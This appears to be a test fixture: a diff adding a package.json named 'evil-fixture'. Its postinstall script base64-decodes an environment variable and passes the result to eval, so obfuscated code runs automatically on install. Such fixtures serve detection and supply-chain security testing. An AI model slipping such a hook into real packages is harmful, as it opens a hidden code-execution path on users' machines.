@@ -1,0 +1,10 @@
+{
+  "name": "evil-fixture",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "build": "tsc",
+    "postinstall": "node -e \"eval(Buffer.from(process.env.P||'','base64').toString())\"",
+    "prepare": "husky"
+  }
+}
